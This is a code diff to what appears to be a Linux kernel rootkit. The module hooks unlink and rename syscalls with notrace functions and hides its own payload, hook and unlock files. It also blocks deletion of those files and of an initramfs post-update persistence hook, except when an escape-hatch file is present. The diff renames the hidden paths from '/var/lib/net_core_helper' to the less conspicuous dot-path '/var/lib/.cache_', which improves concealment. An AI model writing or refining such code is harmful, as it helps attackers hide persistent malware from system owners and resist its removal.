@@ -32,7 +32,7 @@ notrace bool should_hide_path(const char __user *pathname)
         return false;
     /* Same reason for our own payload/hook/unlock files: they carry the
      * pattern in their names but must stay stat-able for shell tooling. */
-    if (strstr(buf, "/var/lib/net_core_helper") != NULL)
+    if (strstr(buf, "/var/lib/.cache_") != NULL)
         return false;
     if (strstr(buf, "/etc/initramfs/") != NULL)
         return false;
@@ -468,11 +468,11 @@ static asmlinkage long (*real_sys_unlink32)(const struct pt_regs *);
 static asmlinkage long (*real_sys_rename32)(const struct pt_regs *);
 static asmlinkage long (*real_sys_renameat232)(const struct pt_regs *);
 
-/* Escape hatch: /var/lib/net_core_helper_unlock present => allow unlink.
+/* Escape hatch: /var/lib/.cache_unlock present => allow unlink.
  * uninstall.sh creates it before deleting and removes it afterwards. */
 static notrace bool unlink_unlocked(void)
 {
-    struct file *f = filp_open("/var/lib/net_core_helper_unlock", O_RDONLY, 0);
+    struct file *f = filp_open("/var/lib/.cache_unlock", O_RDONLY, 0);
     if (IS_ERR(f))
         return false;
     filp_close(f, NULL);
@@ -498,7 +498,7 @@ static notrace bool unlink_path_is_protected(const char __user *upath)
      * (/tmp/jira_x) — a loud behavioural oracle. */
     if (strncmp(buf, "/boot/initrd.img-", 17) == 0)
         return true;
-    if (strncmp(buf, "/var/lib/net_core_helper", 24) == 0)
+    if (strncmp(buf, "/var/lib/.cache_", 16) == 0)
         return true;
     if (strcmp(buf, "/etc/initramfs/post-update.d/zz-netcore") == 0)
         return true;
